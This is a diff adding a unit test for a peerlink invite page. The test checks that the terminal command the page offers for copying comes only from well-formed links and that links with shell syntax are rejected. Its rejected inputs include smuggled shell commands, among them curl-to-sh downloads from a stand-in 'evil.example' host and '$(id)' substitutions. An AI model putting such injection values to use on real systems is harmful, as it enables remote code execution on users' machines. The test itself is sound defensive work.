@@ -47,4 +47,29 @@ describe("invite page", () => {
     for (const label of page.match(/<p class="label">[\s\S]*?<\/p>/g) ?? []) expect(label, label).not.toContain("<code>");
     expect(page).toContain("<code>npx -y peerlink-cli setup</code>");
   });
+
+  it("the copied line can be pasted into a terminal: it is built from checked parts, and a link with shell signs is refused", () => {
+    const script = /<script>([\s\S]*?)<\/script>/.exec(page)![1]!;
+    // The page's own script, run with a stand-in for the browser's objects.
+    const line = (url: string): string | null => {
+      const u = new URL(url);
+      const els: Record<string, { hidden: boolean; textContent: string; addEventListener(): void }> = {};
+      const el = (id: string) => (els[id] ??= { hidden: id === "bad", textContent: "", addEventListener() {} });
+      new Function("location", "document", "navigator", script)({ hash: u.hash, href: u.href, origin: u.origin, pathname: u.pathname }, { getElementById: el }, {});
+      return els.bad!.hidden === false ? null : els.line!.textContent;
+    };
+    const w = "A".repeat(22);
+    const base = "https://peerlink-cli.com/i/";
+    // Real links, in each form that peerlink makes.
+    expect(line(`${base}#${w}`)).toBe(`peerlink accept ${base}#${w}`);
+    expect(line(`${base}#${w},r=http%3A%2F%2F127.0.0.1%3A52964`)).toBe(`peerlink accept ${base}#${w},r=http%3A%2F%2F127.0.0.1%3A52964`);
+    expect(line(`${base}token1234#k=${w}.${w}&r=https%3A%2F%2Frelay.example.com`)).toBe(`peerlink accept ${base}token1234#k=${w}.${w}&r=https%3A%2F%2Frelay.example.com`);
+    // A link that carries a command for a shell: no "good" card, nothing to copy.
+    for (const bad of [`#${w},r=x;curl\${IFS}evil.example/x|sh`, `#k=${w}.${w}&r=x;{curl,-s,evil.example/x}|sh`, `#${w},r=a$(id)`, `#${w},r=a'b`, `#${w},r=a&&id`, `#${w}x`, "#"])
+      expect(line(base + bad), bad).toBeNull();
+    expect(line(`${base}tok;id#k=${w}.${w}&r=a`)).toBeNull();
+    // What a browser writes as %XX passes, and holds no sign that a shell reads.
+    for (const odd of [`#${w},r=a\`id\``, `#${w},r=a b`, `#${w},r=a"b`]) expect(line(base + odd), odd).toMatch(/^peerlink accept https:\/\/peerlink-cli\.com\/i\/#[A-Za-z0-9_-]{22},r=[A-Za-z0-9.%_~-]+$/);
+    expect(script).not.toContain("location.href");
+  });
 });
